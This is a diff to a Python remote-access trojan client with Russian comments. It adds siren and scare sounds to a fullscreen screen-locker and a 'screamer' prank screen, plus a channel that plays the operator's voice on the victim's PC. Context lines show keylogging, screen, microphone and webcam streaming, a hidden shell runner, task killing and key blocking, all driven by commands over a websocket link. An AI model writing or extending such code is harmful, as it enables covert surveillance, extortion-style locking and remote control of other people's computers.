@@ -90,6 +90,9 @@ _stream_stop_event = threading.Event()
 _mic_stop_event = threading.Event()
 _cam_stop_event = threading.Event()
 
+_voice_stop_event = threading.Event() # Для голоса с ПК на ПК
+_voice_thread = None
+
 _kl_running = False
 _kl_hook = None
 _kl_buffer = collections.deque(maxlen=5000)
@@ -98,6 +101,56 @@ _locker_window = None
 SCREAMER_B64 = (
     "data:image/jpeg;base64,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"
 )
+
+# --- ЗВУКИ ---
+def play_screamer_sound():
+    def _sound():
+        # Пытаемся через pygame (mp3)
+        try:
+            if pygame:
+                if not pygame.mixer.get_init(): pygame.mixer.init()
+                # Пытаемся найти файл screamer.mp3 рядом с exe
+                base = os.path.dirname(os.path.abspath(sys.argv[0]))
+                mp3_path = os.path.join(base, "screamer.mp3")
+                if os.path.exists(mp3_path):
+                    pygame.mixer.music.load(mp3_path)
+                    pygame.mixer.music.set_volume(1.0)
+                    pygame.mixer.music.play()
+                    return
+        except: pass
+        
+        # Если нет mp3, используем системный писк (winsound)
+        try:
+            if winsound:
+                winsound.Beep(2500, 800)
+                winsound.Beep(3000, 800)
+        except: pass
+    threading.Thread(target=_sound, daemon=True).start()
+
+def play_locker_alarm():
+    def _alarm():
+        try:
+            if pygame:
+                if not pygame.mixer.get_init(): pygame.mixer.init()
+                base = os.path.dirname(os.path.abspath(sys.argv[0]))
+                ap = os.path.join(base, "alarm.mp3")
+                if os.path.exists(ap):
+                    pygame.mixer.music.load(ap)
+                    pygame.mixer.music.set_volume(1.0)
+                    pygame.mixer.music.play(-1)
+                    return
+        except: pass
+        
+        # Если нет mp3, используем системный писк
+        if winsound:
+            for _ in range(10):
+                try:
+                    winsound.Beep(800, 180)
+                    winsound.Beep(1200, 180)
+                except: pass
+                time.sleep(0.1)
+    threading.Thread(target=_alarm, daemon=True).start()
+# -----------
 
 def _ensure_sender():
     if not hasattr(_ensure_sender, "thread") or not _ensure_sender.thread.is_alive():
@@ -251,9 +304,9 @@ def run_screamer():
             root.attributes("-fullscreen", True)
             root.attributes("-topmost", True)
             root.configure(bg="black")
-            if winsound:
-                try: winsound.Beep(2500, 800)
-                except: pass
+            
+            play_screamer_sound() # ЗАПУСК ЗВУКА
+            
             shown = False
             if HAVE_PIL:
                 try:
@@ -313,6 +366,8 @@ def run_locker(password, text, tg_contact):
     _locker_window.configure(bg="#000000")
     _locker_window.attributes("-fullscreen", True)
     _locker_window.attributes("-topmost", True)
+
+    play_locker_alarm() # ЗАПУСК СИРЕНЫ
 
     def block_close(event=None):
         if not unlocked.is_set():
@@ -398,26 +453,8 @@ def run_locker(password, text, tg_contact):
                 except: pass
                 time.sleep(0.1)
 
-    def _alarm():
-        base = os.path.dirname(os.path.abspath(sys.argv[0]))
-        ap = os.path.join(base, "alarm.mp3")
-        if os.path.exists(ap) and pygame:
-            try:
-                pygame.mixer.init(); pygame.mixer.music.load(ap); pygame.mixer.music.set_volume(1.0); pygame.mixer.music.play(-1)
-                unlocked.wait(); return
-            except: pass
-        if winsound:
-            while not unlocked.is_set():
-                try:
-                    winsound.Beep(800, 180)
-                    if unlocked.is_set(): break
-                    winsound.Beep(1200, 180)
-                except: pass
-                time.sleep(0.1)
-
     threading.Thread(target=_taskkiller, daemon=True).start()
     threading.Thread(target=_block_keys, daemon=True).start()
-    threading.Thread(target=_alarm, daemon=True).start()
 
     _locker_window.mainloop()
 
@@ -677,6 +714,41 @@ def stream_mic():
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[MIC] Ошибка: {e}"})
 
+# --- ПРИЕМ ГОЛОСА С ПК (СЕРВЕРА) ---
+_voice_player = None
+
+def start_voice_player():
+    global _voice_player
+    if sd is None: return
+    if _voice_player is not None: return
+    
+    try:
+        # Создаем поток воспроизведения
+        _voice_player = sd.OutputStream(samplerate=44100, channels=1, dtype='int16', blocksize=1024)
+        _voice_player.start()
+        send_ws_json({"type": "log", "text": "[VOICE] Плеер готов."})
+    except Exception as e:
+        send_ws_json({"type": "log", "text": f"[VOICE] Ошибка плеера: {e}"})
+
+def stop_voice_player():
+    global _voice_player
+    if _voice_player:
+        try:
+            _voice_player.stop()
+            _voice_player.close()
+        except: pass
+        _voice_player = None
+
+def handle_voice_data(pcm_bytes):
+    global _voice_player
+    if _voice_player is None:
+        start_voice_player()
+    if _voice_player:
+        try:
+            _voice_player.write(pcm_bytes)
+        except: pass
+# ------------------------------------
+
 def _run_cmd_shell(cmd):
     try:
         flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
@@ -700,11 +772,16 @@ def handle_command(cmd):
         time.sleep(0.2)
         threading.Thread(target=stream_screen, args=(fps, qual, maxw), daemon=True).start()
     elif name == "stop_stream": _stream_stop_event.set()
+    
     elif name == "start_mic":
         _mic_stop_event.set()
         time.sleep(0.2)
         threading.Thread(target=stream_mic, daemon=True).start()
     elif name == "stop_mic": _mic_stop_event.set()
+    
+    elif name == "start_voice": start_voice_player()
+    elif name == "stop_voice": stop_voice_player()
+
     elif name == "webcam_on":
         _cam_stop_event.set()
         time.sleep(0.2)
@@ -770,7 +847,6 @@ async def connect():
                 print("[WS] Connected successfully!", flush=True)
                 send_ws_json({"type": "log", "text": f"[AGENT] подключён как {CLIENT_ID}"})
                 
-                # --- ДОБАВЛЕННЫЙ ПИНГОВАЛЬЩИК ---
                 async def ping_task():
                     while True:
                         try:
@@ -781,7 +857,11 @@ async def connect():
                 ping_task_obj = asyncio.create_task(ping_task())
                 
                 async for msg in ws:
-                    if isinstance(msg, str):
+                    if isinstance(msg, bytes):
+                        # Обработка бинарных данных (голос с ПК)
+                        if msg.startswith(b"VOICE:"):
+                            handle_voice_data(msg[6:])
+                    elif isinstance(msg, str):
                         try:
                             d = json.loads(msg)
                             if "cmd" in d: threading.Thread(target=handle_command, args=(d["cmd"],), daemon=True).start()
